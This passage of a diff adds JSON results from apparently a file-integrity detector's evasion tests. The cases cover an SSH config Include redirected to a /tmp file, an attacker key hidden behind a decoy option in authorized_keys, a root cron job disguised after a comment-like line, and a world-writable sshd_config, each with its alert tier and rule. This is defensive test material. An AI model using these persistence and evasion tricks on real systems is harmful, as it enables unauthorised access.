+        "path": "/opt/app/deploy.sh",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.37
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/deploy.sh",
+        "tier": "alert",
+        "why": [
+         "changed cat \"cat > /etc/myapp/motd <<'EOF'\\n<<heredoc>>\\nWelcome to myapp\" -> \"cat > /etc/myapp/motd <<'EOF'\\n<<heredoc>>\\nWelcome to myap...\" [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.29
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/deploy.sh",
+        "tier": "critical",
+        "why": [
+         "changed cat \"cat > /etc/myapp/motd <<'EOF'\\n<<heredoc>>\\nWelcome to myapp\" -> \"cat > /etc/myapp/motd <<'EOF'\\n<<heredoc>>\\nWelcome to myap...\" [shell-dangerous] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.38
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/deploy.sh",
+        "tier": "critical",
+        "why": [
+         "changed cat \"cat > /etc/myapp/motd <<'EOF'\\n<<heredoc>>\\nWelcome to myapp\" -> \"cat > /etc/myapp/motd <<'EOF'\\n<<heredoc>>\\nWelcome to myap...\" [shell-dangerous] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.32
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "E21",
+  "label": "evasion",
+  "group": "parser-differential",
+  "desc": "sshd: Include redirected to attacker file",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.27
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "changed include \"'/etc/ssh/sshd_config.d/*.conf'\" -> '/tmp/e.conf' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.61
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "changed include \"'/etc/ssh/sshd_config.d/*.conf'\" -> '/tmp/e.conf' [ssh-include-match] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.69
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "changed include \"'/etc/ssh/sshd_config.d/*.conf'\" -> '/tmp/e.conf' [ssh-include-match] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.67
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "E22",
+  "label": "evasion",
+  "group": "parser-differential",
+  "desc": "authorized_keys: attacker key hidden behind a decoy quoted option",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/home/alice/.ssh/authorized_keys",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/home/alice/.ssh/authorized_keys",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.13
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 18.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/home/alice/.ssh/authorized_keys",
+        "tier": "alert",
+        "why": [
+         "added ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIAttackerKeyAttackerKeyAttacker99 +'command=\"echo ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIAlice\"...' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.25
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/home/alice/.ssh/authorized_keys",
+        "tier": "alert",
+        "why": [
+         "added ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIAttackerKeyAttackerKeyAttacker99 +'command=\"echo ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIAlice\"...' [authkeys-any] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.29
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/home/alice/.ssh/authorized_keys",
+        "tier": "alert",
+        "why": [
+         "added ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIAttackerKeyAttackerKeyAttacker99 +'command=\"echo ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIAlice\"...' [authkeys-any] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.29
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "E23",
+  "label": "evasion",
+  "group": "comment-as-code",
+  "desc": "cron.d: payload job after a '#'-looking indented line",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/cron.d/backup",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 22.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/cron.d/backup",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.39
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 21.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/cron.d/backup",
+        "tier": "alert",
+        "why": [
+         "added job +'* * * * * root /tmp/x' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.31
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/cron.d/backup",
+        "tier": "critical",
+        "why": [
+         "added job +'* * * * * root /tmp/x' [cron-malicious-looking,cron-new-or-changed] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.27
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/cron.d/backup",
+        "tier": "critical",
+        "why": [
+         "added job +'* * * * * root /tmp/x' [cron-malicious-looking,cron-new-or-changed] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.3
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "E24",
+  "label": "evasion",
+  "group": "metadata",
+  "desc": "sshd_config made world-writable, content unchanged",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 15.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "metadata (became world-writable (0644 -> 0666)) [builtin-ww] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.26
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 17.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "metadata (became world-writable (0644 -> 0666)) [builtin-ww] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.07
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 12.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "metadata (became world-writable (0644 -> 0666)) [builtin-ww] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.06
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 13.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "metadata (became world-writable (0644 -> 0666)) [builtin-ww] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.06
+       }
+      ]
+     }
+    }
+   }
+  ]
+ }
+]
